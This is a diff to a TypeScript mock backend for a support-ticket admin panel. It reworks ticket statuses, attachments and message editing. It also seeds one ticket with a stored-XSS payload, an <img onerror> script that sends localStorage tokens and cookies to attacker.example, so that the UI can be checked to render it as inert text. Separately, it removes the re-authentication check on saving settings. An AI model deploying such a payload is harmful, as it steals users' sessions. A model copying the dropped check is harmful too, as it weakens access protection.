@@ -1,11 +1,29 @@
 import { randomUUID } from 'node:crypto'
 import type { MockContext, MockModule, MockResult } from '../types.ts'
 import { orders } from './billing-store.ts'
+import { userStore } from './users.ts'
+import {
+  attachmentView,
+  IMAGE_MAX_BYTES,
+  imageById,
+  imageInfo,
+  imagesOfMessage,
+  imagesWhere,
+  multipartFile,
+  seedImage,
+  storeImage,
+} from '../ticket-images.ts'
+
+// 图片张数：一条回复最多 10 张（Go 的 RoundImageLimit），整张工单累计 50 张（TicketImageLimit）
+const ROUND_IMAGE_LIMIT = 10
+const TICKET_IMAGE_LIMIT = 50
+const UUID_RE = /^[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}$/i
 
 // ---------------------------------------------------------------------------
 // 状态放在模块级变量里，vite 重启即复原。时间相对启动时刻生成。
 // ---------------------------------------------------------------------------
-type Status = 'open' | 'pending_user' | 'pending_agent' | 'escalated' | 'resolved' | 'closed'
+// 迁移 00162：只有未解决 / 已解决；升级只记 escalated_at，状态仍是 open
+type Status = 'open' | 'resolved'
 type Priority = 'low' | 'normal' | 'high' | 'urgent'
 
 interface Msg {
@@ -13,8 +31,10 @@ interface Msg {
   author_kind: 'user' | 'agent' | 'system'
   author_name: string | null
   body: string
-  internal_note: boolean
   created_at: string
+  edited?: boolean
+  withdrawn?: boolean
+  version?: number
 }
 
 interface Row {
@@ -30,7 +50,6 @@ interface Row {
   user_id: string
   user_email: string
   user_active_plan: string | null
-  assigned_to: string | null
   sla_first_response_due: string
   sla_resolution_due: string
   first_responded_at: string | null
@@ -46,17 +65,10 @@ const at = (minutesAgo: number) => new Date(Date.now() - minutesAgo * MIN).toISO
 // support.slaHours：[首次响应, 解决] 小时
 const SLA: Record<Priority, [number, number]> = { urgent: [1, 8], high: [4, 24], normal: [12, 72], low: [24, 168] }
 const PRIORITY_ORDER: Record<Priority, number> = { urgent: 0, high: 1, normal: 2, low: 3 }
-const AGENT_SETTABLE = new Set(['resolved', 'closed', 'escalated', 'pending_agent'])
+const AGENT_SETTABLE = new Set(['open', 'resolved', 'escalated'])
 
-/** 固定的另外三位客服；当前登录的管理员也会出现在可指派目录里 */
-const STAFF = [
-  { id: '0b6f1c2a-1111-4a00-8000-000000000001', email: 'zhoumin@example.test', display_name: '周敏' },
-  { id: '0b6f1c2a-1111-4a00-8000-000000000002', email: 'tangyiming@example.test', display_name: '唐一鸣' },
-  { id: '0b6f1c2a-1111-4a00-8000-000000000003', email: 'night-shift@example.test' },
-] as const
-
-function msg(kind: Msg['author_kind'], name: string | null, body: string, minutesAgo: number, internal = false): Msg {
-  return { id: randomUUID(), author_kind: kind, author_name: name, body, internal_note: internal, created_at: at(minutesAgo) }
+function msg(kind: Msg['author_kind'], name: string | null, body: string, minutesAgo: number): Msg {
+  return { id: randomUUID(), author_kind: kind, author_name: name, body, created_at: at(minutesAgo) }
 }
 
 function seed(
@@ -86,10 +98,9 @@ function seed(
     user_id: randomUUID(),
     user_email: email,
     user_active_plan: plan,
-    assigned_to: null,
     sla_first_response_due: new Date(created + first * 3_600_000).toISOString(),
     sla_resolution_due: new Date(created + resolve * 3_600_000).toISOString(),
-    first_responded_at: messages.find((m) => m.author_kind === 'agent' && !m.internal_note)?.created_at ?? null,
+    first_responded_at: messages.find((m) => m.author_kind === 'agent')?.created_at ?? null,
     escalated_at: null,
     closed_reason: null,
     related_order_id: null,
@@ -98,13 +109,16 @@ function seed(
   }
 }
 
+// 真实遇到过的注入尝试（2026-10-31）：主题与正文塞 <img onerror>，把 localStorage 里的令牌与 cookie 外带到 attacker.example。
+// 渲染必须原样显示成文字（React 按文本插入），页面里不能出现真的 img / onerror。
+const XSS_PAYLOAD = `<img src=x onerror="var t=localStorage.getItem('token')||localStorage.getItem('auth_data')||document.cookie;new Image().src='https://attacker.example/t?k='+encodeURIComponent(location.host)+'&d='+encodeURIComponent(t);">`
+
 const rows: Row[] = [
-  seed(4821, '香港节点晚高峰丢包严重', 'wu.qing@example.org', '标准版', 'technical', 'high', 'open', 18, [
+  seed(4822, `流量异常 ${XSS_PAYLOAD}`, 'inject.attempt@example.test', null, 'traffic', 'urgent', 'open', 3, [msg('user', null, XSS_PAYLOAD, 3)]),
+  seed(4821, '香港节点晚高峰丢包严重', 'wu.qing@example.org', '标准版', 'slow', 'high', 'open', 18, [
     msg('user', null, '每天 9 点到 11 点，HK-HKG-01 丢包大概 15%，看视频卡顿。换了 JP 节点正常。', 18),
   ]),
-  seed(4820, '订阅链接在 Clash 中导入失败', 'tomato@example.test', '家庭版', 'technical', 'normal', 'open', 62, [msg('user', null, 'Clash Verge 提示「解析失败」，截图附上。', 62)], {
-    assigned_to: STAFF[0].id,
-  }),
+  seed(4820, '订阅链接在 Clash 中导入失败', 'tomato@example.test', '家庭版', 'connect', 'normal', 'open', 62, [msg('user', null, 'Clash Verge 提示「解析失败」，截图附上。', 62)]),
   seed(
     4818,
     '支付宝付款后订单仍显示待支付',
@@ -112,13 +126,12 @@ const rows: Row[] = [
     '标准版',
     'billing',
     'urgent',
-    'escalated',
+    'open',
     184,
     [
       msg('user', null, '已经扣款了，订单 PD-2609-3290 还是待支付。', 184),
       msg('system', null, '首次响应超时，系统自动升级', 120),
       msg('agent', '林舟', '已收到，正在和支付渠道核对回调，稍后给您答复。', 110),
-      msg('agent', '林舟', '渠道那边回调确实丢了，等对账结果再补单。', 100, true),
       msg('user', null, '好的，麻烦尽快。', 95),
     ],
     { escalated_at: at(120) },
@@ -128,49 +141,49 @@ const rows: Row[] = [
     '想把套餐从标准版升级到专业版',
     'grace.h@mail.example.org',
     '专业版',
-    'subscription',
+    'other',
     'low',
-    'pending_user',
+    'open',
     300,
     [msg('user', null, '剩余天数可以折算吗？', 300), msg('agent', '周敏', '可以，按剩余价值折算后补差价。需要我帮您操作吗？', 270)],
-    { assigned_to: STAFF[0].id },
   ),
-  seed(4812, '账号被盗，登录记录里有陌生 IP', 'sec.check@mail.example.com', null, 'account', 'high', 'open', 7 * 60, [msg('user', null, '昨晚收到异地登录提醒，我已经改了密码。', 7 * 60)]),
+  seed(4812, '账号被盗，登录记录里有陌生 IP', 'sec.check@mail.example.com', null, 'other', 'high', 'open', 7 * 60, [msg('user', null, '昨晚收到异地登录提醒，我已经改了密码。', 7 * 60)]),
   seed(
     4809,
     '设备数超限无法登录',
     'k.liu@mail.example.net',
     '家庭版',
-    'account',
+    'other',
     'normal',
     'resolved',
     26 * 60,
     [
       msg('user', null, '家里第 7 台设备连不上。', 26 * 60),
       msg('agent', '林舟', '已将您的订阅设备上限临时调整为 8 台。', 25 * 60),
-      msg('system', null, '客服将工单状态改为 resolved', 25 * 60),
+      msg('system', null, '客服将工单标为已解决', 25 * 60),
     ],
-    { resolved_at: at(25 * 60) },
+    { resolved_at: at(25 * 60), closed_reason: 'agent_closed' },
   ),
-  seed(4801, '误提交，已自己解决', 'mira@example.com', '标准版', 'general', 'low', 'closed', 50 * 60, [msg('user', null, '不好意思，已经可以用了。', 50 * 60), msg('system', null, '用户撤回了工单', 49 * 60)], {
+  seed(4801, '误提交，已自己解决', 'mira@example.com', '标准版', 'other', 'low', 'resolved', 50 * 60, [msg('user', null, '不好意思，已经可以用了。', 50 * 60), msg('system', null, '用户撤回了工单', 49 * 60)], {
     closed_reason: 'withdrawn',
+    resolved_at: at(49 * 60),
   }),
-  // support:auto_close：客服回复后用户 24 小时没动静，系统自动关闭
+  // support:auto_close：未解决的单 3 天没有新消息，系统自动解决
   seed(
     4800,
     '换设备后如何迁移订阅',
     'kai@example.com',
     '标准版',
-    'subscription',
+    'other',
     'low',
-    'closed',
+    'resolved',
     55 * 60,
     [
       msg('user', null, '新手机上要重新导入订阅吗？旧手机还能继续用吗？', 55 * 60),
       msg('agent', '林舟', '在新设备上复制订阅链接导入即可，旧设备不受影响。', 54 * 60),
-      msg('system', null, '客服回复后 24 小时内没有新的回复，工单已自动关闭；如还有问题请新建工单', 30 * 60),
+      msg('system', null, '3 天没有新消息，工单已自动解决', 30 * 60),
     ],
-    { closed_reason: 'auto_closed' },
+    { closed_reason: 'auto_closed', resolved_at: at(30 * 60) },
   ),
 ]
 
@@ -185,11 +198,31 @@ if (unpaid && billingTicket) {
 // 再造一批旧工单，让「加载更多」有东西可翻
 for (let i = 0; i < 26; i++) {
   rows.push(
-    seed(4700 - i, `历史咨询 #${i + 1}：节点切换后速度变化`, `user${i + 1}@example.com`, i % 3 ? '标准版' : null, 'general', i % 4 === 0 ? 'normal' : 'low', i % 5 === 0 ? 'pending_user' : 'resolved', (60 + i) * 60, [
+    seed(4700 - i, `历史咨询 #${i + 1}：节点切换后速度变化`, `user${i + 1}@example.com`, i % 3 ? '标准版' : null, 'slow', i % 4 === 0 ? 'normal' : 'low', i % 5 === 0 ? 'open' : 'resolved', (60 + i) * 60, [
       msg('user', null, '切换节点后速度有变化，想确认一下是不是正常的。', (60 + i) * 60),
       msg('agent', '唐一鸣', '属于正常波动，不同线路出口不同。', (59 + i) * 60),
-    ]),
+    ], i % 5 === 0 ? {} : { resolved_at: at((59 + i) * 60), closed_reason: 'agent_closed' }),
   )
+}
+
+// 工单里点用户开的是用户详情抽屉：提单人要是用户列表里真有的人（按邮箱名对上，邮箱随之对齐），
+// 关联订单那张单的提单人就是下单的人；对不上的照旧是随机 id（抽屉里显示「不存在或已删除」）
+for (const r of rows) {
+  const local = r.user_email.split('@')[0]
+  const u = r.related_order_id
+    ? userStore.find((x) => x.id === orders.find((o) => o.id === r.related_order_id)?.user_id)
+    : userStore.find((x) => x.email.split('@')[0] === local)
+  if (u) {
+    r.user_id = u.id
+    r.user_email = u.email
+  }
+}
+
+// 「在 Clash 中导入失败」那张说了「截图附上」：第一条消息挂两张演示图
+{
+  const shot = rows.find((r) => r.subject.startsWith('订阅链接在 Clash'))!
+  seedImage(shot.user_id, shot.id, shot.messages[0]!.id)
+  seedImage(shot.user_id, shot.id, shot.messages[0]!.id, [46, 125, 80])
 }
 
 // 设计稿给了 13 条快捷回复，撑起「前 4 个 + 全部 N」浮层
@@ -213,7 +246,13 @@ let macros = [
 // 视图：与 Go 的 json tag 一致——omitempty 的字段为空时省略，closed_reason / related_order 恒在
 // ---------------------------------------------------------------------------
 function breached(t: Row): boolean {
-  return t.first_responded_at === null && Date.parse(t.sla_first_response_due) < Date.now() && t.status !== 'resolved' && t.status !== 'closed'
+  return t.first_responded_at === null && Date.parse(t.sla_first_response_due) < Date.now() && t.status === 'open'
+}
+
+/** 待处理：未解决且最后一条非系统消息的作者不是客服（同 Go 的 awaiting_agent） */
+function awaitingAgent(t: Row): boolean {
+  const last = [...t.messages].reverse().find((m) => m.author_kind !== 'system')
+  return t.status === 'open' && last?.author_kind !== 'agent'
 }
 
 function relatedOrder(t: Row): { id: string; order_no: string } | null {
@@ -225,7 +264,7 @@ function lastReplyAt(t: Row): string {
   return t.messages.reduce((max, m) => (m.created_at > max ? m.created_at : max), t.created_at)
 }
 
-function view(t: Row, assignees: ReadonlyArray<{ id: string; email: string }>, detail: boolean): Record<string, unknown> {
+function view(t: Row, detail: boolean): Record<string, unknown> {
   const out: Record<string, unknown> = {
     id: t.id,
     ticket_no: t.ticket_no,
@@ -240,34 +279,26 @@ function view(t: Row, assignees: ReadonlyArray<{ id: string; email: string }>, d
     user_email: t.user_email,
     sla_first_response_due: t.sla_first_response_due,
     sla_resolution_due: t.sla_resolution_due,
-    // R114：详情的计数与最后回复与队列同口径（内部备注、系统消息都算，没有消息时取建单时间）
+    // R114：详情的计数与最后回复与队列同口径（系统消息也算，没有消息时取建单时间）
     message_count: t.messages.length,
     last_reply_at: lastReplyAt(t),
     closed_reason: t.closed_reason,
     // R114：详情按 related_order_id 联表出 { id, order_no }；队列恒为 null
     related_order: detail ? relatedOrder(t) : null,
   }
-  if (t.assigned_to) {
-    out.assigned_to = t.assigned_to
-    const who = assignees.find((a) => a.id === t.assigned_to)
-    if (who) out.assignee_email = who.email
-  }
   if (t.first_responded_at) out.first_responded_at = t.first_responded_at
   if (t.escalated_at) out.escalated_at = t.escalated_at
   if (breached(t)) out.sla_breached = true
   if (detail) {
     if (t.user_active_plan) out.user_active_plan = t.user_active_plan
-    out.messages = t.messages.map((m) => ({ id: m.id, author_kind: m.author_kind, author_name: m.author_name, body: m.body, ...(m.internal_note ? { internal_note: true } : {}), created_at: m.created_at }))
+    // 提单 IP：Go 来自审计 ticket.create 的封存来源；假数据用文档段 IP，按工单号定下来
+    out.created_ip = `203.0.113.${10 + ([...t.ticket_no].reduce((s, c) => s + c.charCodeAt(0), 0) % 200)}`
+    out.messages = t.messages.map((m) => ({ id: m.id, author_kind: m.author_kind, author_name: m.author_name, body: m.withdrawn ? '' : m.body, edited: m.edited ?? false, withdrawn: m.withdrawn ?? false, version: m.version ?? 1, attachments: m.withdrawn ? [] : imagesOfMessage(m.id), created_at: m.created_at }))
   } else {
-    const last = [...t.messages].reverse().find((m) => !m.internal_note && m.author_kind !== 'system')
+    const last = [...t.messages].reverse().find((m) => m.author_kind !== 'system')
     if (last) out.last_message_author_kind = last.author_kind
   }
   return out
-}
-
-function assigneesFor(ctx: MockContext) {
-  // 后台不分权限：当前管理员总在可指派名单里
-  return [{ id: ctx.user.userId, email: ctx.user.email, ...(ctx.user.displayName ? { display_name: ctx.user.displayName } : {}) }, ...STAFF]
 }
 
 function find(ctx: MockContext): Row | undefined {
@@ -294,25 +325,47 @@ const touch = (t: Row) => {
   t.updated_at = new Date().toISOString()
 }
 
-const supportSettings = { wait_for_reply: false, auto_close_enabled: false, auto_close_hours: 24, max_open_tickets: 5 }
+async function reviseMessage(ctx: MockContext, withdraw: boolean) {
+  const body = await ctx.body()
+  if (!body) return ctx.fail(400, 'bad_request', '请求体不是合法的 JSON')
+  const allowed = withdraw ? ['version'] : ['body', 'version']
+  if (Object.keys(body).some((k) => !allowed.includes(k))) return ctx.fail(400, 'bad_request', '请求含未知字段')
+  await ctx.idempotent(withdraw ? 'admin_ticket_message_withdraw' : 'admin_ticket_message_edit', () => {
+    const t = find(ctx)
+    if (!t) return notFound
+    const m = t.messages.find((m) => m.id === ctx.params.message_id)
+    if (!m) return { status: 404, body: envelope('not_found', '消息不存在') }
+    if (m.author_kind !== 'agent') return { status: 409, body: envelope('conflict', '这条消息不能编辑') }
+    if (m.withdrawn) return { status: 409, body: envelope('conflict', '这条消息已经撤回') }
+    if (!Number.isInteger(body.version) || Number(body.version) < 1) return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { version: '请提供消息当前版本' }) }
+    if (body.version !== (m.version ?? 1)) return { status: 409, body: envelope('conflict', '消息已经被修改，请刷新后重试') }
+    const text = typeof body.body === 'string' ? body.body.trim() : ''
+    if (!withdraw && ((text.length === 0 && imagesOfMessage(m.id).length === 0) || [...text].length > 5000 || text.includes('\u0000'))) {
+      return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { body: '内容需在 1–5000 字之间' }) }
+    }
+    m.body = withdraw ? '' : text
+    m.edited = !withdraw
+    m.withdrawn = withdraw
+    m.version = (m.version ?? 1) + 1
+    return { status: 200, body: { ok: true } }
+  })
+}
+
+// 自动关闭固定 3 天，不再可设
+const supportSettings = { wait_for_reply: false, max_open_tickets: 5 }
 
 async function saveSupportSettings(ctx: MockContext): Promise<MockResult> {
   const body = await ctx.body()
   if (!body) return { status: 400, body: envelope('bad_request', '请求体不是合法的 JSON') }
-  const unknown = Object.keys(body).filter((k) => !['wait_for_reply', 'auto_close_enabled', 'auto_close_hours', 'max_open_tickets'].includes(k))
+  const unknown = Object.keys(body).filter((k) => !['wait_for_reply', 'max_open_tickets'].includes(k))
   if (unknown.length) return { status: 400, body: envelope('bad_request', `未知字段：${unknown.join(', ')}`) }
   const fields: Record<string, string> = {}
   if (typeof body.wait_for_reply !== 'boolean') fields.wait_for_reply = '必填'
-  if (typeof body.auto_close_enabled !== 'boolean') fields.auto_close_enabled = '必填'
-  if (typeof body.auto_close_hours !== 'number' || !Number.isInteger(body.auto_close_hours)) fields.auto_close_hours = '必填'
-  else if (body.auto_close_hours < 1 || body.auto_close_hours > 720) fields.auto_close_hours = '自动关闭时长要在 1 到 720 小时之间'
   if (typeof body.max_open_tickets !== 'number' || !Number.isInteger(body.max_open_tickets)) fields.max_open_tickets = '必填'
   else if (body.max_open_tickets < 1 || body.max_open_tickets > 50) fields.max_open_tickets = '同时打开的工单上限要在 1 到 50 之间'
   if (Object.keys(fields).length) return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', fields) }
   Object.assign(supportSettings, {
     wait_for_reply: body.wait_for_reply === true,
-    auto_close_enabled: body.auto_close_enabled === true,
-    auto_close_hours: body.auto_close_hours as number,
     max_open_tickets: body.max_open_tickets as number,
   })
   return { status: 200, body: { ...supportSettings } }
@@ -320,28 +373,27 @@ async function saveSupportSettings(ctx: MockContext): Promise<MockResult> {
 
 export const tickets: MockModule = {
   routes: {
+    'PATCH /v1/tickets/:id/messages/:message_id': (ctx) => reviseMessage(ctx, false),
+    'POST /v1/tickets/:id/messages/:message_id/withdraw': (ctx) => reviseMessage(ctx, true),
     'GET /v1/settings/support': (ctx) => {
       ctx.send(200, { ...supportSettings })
     },
     'POST /v1/settings/support': async (ctx) => {
-      if (!ctx.requireReauth()) return
       const r = await saveSupportSettings(ctx)
       ctx.send(r.status, r.body)
     },
 
-    'GET /v1/tickets/assignees': (ctx) => {
-      ctx.send(200, { assignees: assigneesFor(ctx) })
-    },
-
-    // 队列：status 逗号分隔（R60）、assigned_to、q（编号 / 标题 / 邮箱模糊）、breached=1、limit ≤ 100（默认 25）、offset
+    // 队列：status 逗号分隔（R60）、q（编号 / 标题 / 邮箱模糊）、breached=1、limit ≤ 100（默认 25）、offset
     'GET /v1/tickets': (ctx) => {
       const qs = ctx.query
       const statuses = (qs.get('status') ?? '').replaceAll(' ', '').split(',').filter(Boolean)
       const priority = qs.get('priority') ?? ''
       const category = qs.get('category') ?? ''
-      const assignee = qs.get('assigned_to') ?? ''
       const text = (qs.get('q') ?? '').toLowerCase()
       const onlyBreach = qs.get('breached') === '1'
+      const onlyAwaiting = qs.get('awaiting_agent') === '1'
+      const sortParam = qs.get('sort') ?? ''
+      if (sortParam !== '' && sortParam !== 'recent') return ctx.fail(422, 'validation_failed', '请求参数不合法', { sort: '不支持的排序' })
       let limit = Number.parseInt(qs.get('limit') ?? '', 10)
       if (!(limit > 0 && limit <= 100)) limit = 25
       const offset = Math.max(0, Number.parseInt(qs.get('offset') ?? '', 10) || 0)
@@ -349,12 +401,16 @@ export const tickets: MockModule = {
         .filter((t) => statuses.length === 0 || statuses.includes(t.status))
         .filter((t) => !priority || t.priority === priority)
         .filter((t) => !category || t.category === category)
-        .filter((t) => !assignee || t.assigned_to === assignee)
-        .filter((t) => !text || `${t.ticket_no} ${t.subject} ${t.user_email}`.toLowerCase().includes(text))
+        // 正文也搜（撤回的消息不参与，同 Go 的 coalesce(r.body, m.body)）
+        .filter((t) => !text || `${t.ticket_no} ${t.subject} ${t.user_email}`.toLowerCase().includes(text) || t.messages.some((m) => !m.withdrawn && m.body.toLowerCase().includes(text)))
         .filter((t) => !onlyBreach || breached(t))
-        .sort((a, b) => Number(b.status === 'escalated') - Number(a.status === 'escalated') || PRIORITY_ORDER[a.priority] - PRIORITY_ORDER[b.priority] || a.created_at.localeCompare(b.created_at))
-      const staff = assigneesFor(ctx)
-      ctx.send(200, { tickets: hits.slice(offset, offset + limit).map((t) => view(t, staff, false)), total: hits.length })
+        .filter((t) => !onlyAwaiting || awaitingAgent(t))
+        .sort((a, b) =>
+          sortParam === 'recent'
+            ? lastReplyAt(b).localeCompare(lastReplyAt(a)) || b.id.localeCompare(a.id)
+            : Number(b.escalated_at !== null) - Number(a.escalated_at !== null) || PRIORITY_ORDER[a.priority] - PRIORITY_ORDER[b.priority] || a.created_at.localeCompare(b.created_at),
+        )
+      ctx.send(200, { tickets: hits.slice(offset, offset + limit).map((t) => view(t, false)), total: hits.length })
     },
 
     // 立即执行 SLA 扫描：静态段，要排在 :id 之前（findRoute 按键顺序匹配）
@@ -362,9 +418,8 @@ export const tickets: MockModule = {
       await ctx.idempotent('admin_ticket_escalate', () => {
         let n = 0
         for (const t of rows) {
-          if (!breached(t) || t.status === 'escalated') continue
-          t.status = 'escalated'
-          t.escalated_at ??= new Date().toISOString()
+          if (!breached(t) || t.escalated_at) continue
+          t.escalated_at = new Date().toISOString()
           t.priority = t.priority === 'low' ? 'normal' : t.priority === 'normal' ? 'high' : 'urgent'
           t.messages.push(msg('system', null, '首次响应超时，系统自动升级', 0))
           touch(t)
@@ -374,53 +429,75 @@ export const tickets: MockModule = {
       })
     },
 
+    // 图片（只读）：后台能看全部工单的已发出图片；关单后已删，回 404
+    'GET /v1/tickets/:id/attachments/:aid': (ctx) => {
+      const t = find(ctx)
+      const a = imageById(ctx.params.aid ?? '')
+      if (!t || !a || a.ticketId !== t.id || a.messageId === null || t.messages.some((m) => m.id === a.messageId && m.withdrawn)) return ctx.fail(404, 'not_found', '图片不存在或已删除')
+      ctx.sendRaw(200, { contentType: a.mime, text: a.bytes })
+    },
+
+    // 客服上传一张图（照 Go 的 AdminUploadAttachment）：不占用户那一轮的张数，只看整张工单 50 张；关闭的不能传；不幂等
+    'POST /v1/tickets/:id/attachments': async (ctx) => {
+      const raw = multipartFile(await ctx.bytes(), ctx.req.headers['content-type'])
+      if (!ctx.req.headers['content-type']?.startsWith('multipart/form-data')) return ctx.fail(400, 'bad_request', '请用表单上传图片')
+      if (!raw) return ctx.fail(422, 'validation_failed', '请求参数校验未通过', { file: '请选择图片' })
+      if (raw.length > IMAGE_MAX_BYTES) return ctx.fail(413, 'payload_too_large', '图片太大，请压缩后再传')
+      const info = imageInfo(raw)
+      if (!info) return ctx.fail(422, 'validation_failed', '请求参数校验未通过', { file: '只支持 JPG、PNG、WebP 图片' })
+      const t = find(ctx)
+      if (!t) return ctx.fail(404, 'not_found', '工单不存在')
+      const total = imagesWhere((a) => a.ticketId === t.id).length
+      if (total >= TICKET_IMAGE_LIMIT) return ctx.fail(409, 'conflict', `这张工单的图片已达 ${TICKET_IMAGE_LIMIT} 张上限`)
+      const a = storeImage({ userId: ctx.user.userId, ticketId: t.id, messageId: null, ...info, bytes: Buffer.from(raw) })
+      ctx.send(201, { ...attachmentView(a), remaining: Math.min(ROUND_IMAGE_LIMIT, TICKET_IMAGE_LIMIT - total) - 1 })
+    },
+
     'GET /v1/tickets/:id': (ctx) => {
       const t = find(ctx)
       if (!t) return ctx.fail(404, 'not_found', '工单不存在')
-      ctx.send(200, view(t, assigneesFor(ctx), true))
+      ctx.send(200, view(t, true))
     },
 
-    // 回复 / 内部备注：非内部回复 → pending_user、清 resolved_at，首回记 first_responded_at；备注不改状态
+    // 回复：状态为 open（已解决的重开）、清 resolved_at，首回记 first_responded_at
     'POST /v1/tickets/:id/reply': async (ctx) => {
       const body = await ctx.body()
       if (!body) return ctx.fail(400, 'bad_request', '请求体不是合法的 JSON')
       await ctx.idempotent('admin_ticket_reply', () => {
         const text = typeof body.body === 'string' ? body.body.trim() : ''
-        const internal = body.internal_note === true
+        const rawIds = body.attachment_ids ?? []
+        if (!Array.isArray(rawIds) || !rawIds.every((s) => typeof s === 'string' && UUID_RE.test(s))) {
+          return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { attachment_ids: '有图片已失效，请重新上传' }) }
+        }
+        const ids = [...new Set(rawIds as string[])]
+        if (ids.length > ROUND_IMAGE_LIMIT) {
+          return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { attachment_ids: `一次最多带 ${ROUND_IMAGE_LIMIT} 张图片` }) }
+        }
         const n = [...text].length
-        if (n < 1 || n > 5000) return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { body: '内容需在 1–5000 字之间' }) }
+        // 带图时正文可以为空（同 Go 的 normalizeReplyBody）
+        if ((n < 1 && ids.length === 0) || n > 5000) return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { body: '内容需在 1–5000 字之间' }) }
         const t = find(ctx)
         if (!t) return notFound
-        t.messages.push(msg('agent', ctx.user.displayName, text, 0, internal))
-        if (!internal) {
-          t.status = 'pending_user'
-          t.resolved_at = null
-          t.closed_reason = null
-          t.first_responded_at ??= new Date().toISOString()
-        }
+        // 只认本人传在这张工单上、还没发出的
+        const ok = ids.every((id) => {
+          const a = imageById(id)
+          return a !== undefined && a.userId === ctx.user.userId && a.ticketId === t.id && a.messageId === null
+        })
+        if (!ok) return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { attachment_ids: '有图片已失效，请重新上传' }) }
+        const m = msg('agent', ctx.user.displayName, text, 0)
+        t.messages.push(m)
+        for (const id of ids) imageById(id)!.messageId = m.id
+        t.status = 'open'
+        t.resolved_at = null
+        t.closed_reason = null
+        t.first_responded_at ??= new Date().toISOString()
         touch(t)
         return { status: 200, body: { ok: true } }
       })
     },
 
-    'POST /v1/tickets/:id/assign': async (ctx) => {
-      const body = await ctx.body()
-      if (!body) return ctx.fail(400, 'bad_request', '请求体不是合法的 JSON')
-      await ctx.idempotent('admin_ticket_assign', () => {
-        const target = typeof body.assigned_to === 'string' ? body.assigned_to : ''
-        if (target && !assigneesFor(ctx).some((a) => a.id === target)) {
-          return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { assigned_to: '该用户没有工单处理权限' }) }
-        }
-        const t = find(ctx)
-        if (!t) return notFound
-        t.assigned_to = target || null
-        touch(t)
-        return { status: 200, body: { ok: true } }
-      })
-    },
-
-    // 改状态：只收 resolved / closed / escalated / pending_agent；写 system 消息；
-    // 人工升级把优先级提到至少 high（R60）；客服关闭写 agent_closed，重新打开清空（R25）
+    // 改状态：只收 open / resolved / escalated；写 system 消息；
+    // escalated 不是状态，只记 escalated_at、优先级提到至少 high、状态变回 open；标已解决写 agent_closed，重新打开清空
     'POST /v1/tickets/:id/status': async (ctx) => {
       const body = await ctx.body()
       if (!body) return ctx.fail(400, 'bad_request', '请求体不是合法的 JSON')
@@ -431,23 +508,24 @@ export const tickets: MockModule = {
         if ([...reason].length > 500) return { status: 422, body: envelope('validation_failed', '请求参数校验未通过', { reason: '原因不能超过 500 个字符' }) }
         const t = find(ctx)
         if (!t) return notFound
-        const before = t.status
-        const next = status as Status
         const now = new Date().toISOString()
+        const next: Status = status === 'resolved' ? 'resolved' : 'open'
+        const before = t.status
         t.status = next
-        t.resolved_at = next === 'resolved' ? (t.resolved_at ?? now) : next === 'closed' ? t.resolved_at : null
-        t.closed_reason = next !== 'closed' ? null : before === 'closed' ? (t.closed_reason ?? 'agent_closed') : 'agent_closed'
-        if (next === 'escalated') {
+        t.resolved_at = next === 'resolved' ? (t.resolved_at ?? now) : null
+        t.closed_reason = next === 'resolved' ? (before === 'resolved' ? (t.closed_reason ?? 'agent_closed') : 'agent_closed') : null
+        if (status === 'escalated') {
           t.escalated_at ??= now
           if (t.priority === 'low' || t.priority === 'normal') t.priority = 'high'
         }
-        t.messages.push(msg('system', null, `客服将工单状态改为 ${next}${reason ? `：${reason}` : ''}`, 0))
+        const label = status === 'resolved' ? '标为已解决' : status === 'escalated' ? '升级' : '重新打开'
+        t.messages.push(msg('system', null, `客服将工单${label}${reason ? `：${reason}` : ''}`, 0))
         touch(t)
         return { status: 200, body: { ok: true } }
       })
     },
 
-    // 快捷回复（R42）：配置类写操作，不带幂等、不要 reauth
+    // 快捷回复（R42）：配置类写操作，不带幂等
     'GET /v1/ticket-macros': (ctx) => {
       const sorted = [...macros].sort((a, b) => a.sort_order - b.sort_order || a.created_at.localeCompare(b.created_at))
       ctx.send(200, { macros: sorted.map((m) => ({ id: m.id, title: m.title, body: m.body, sort_order: m.sort_order, updated_at: m.updated_at })) })
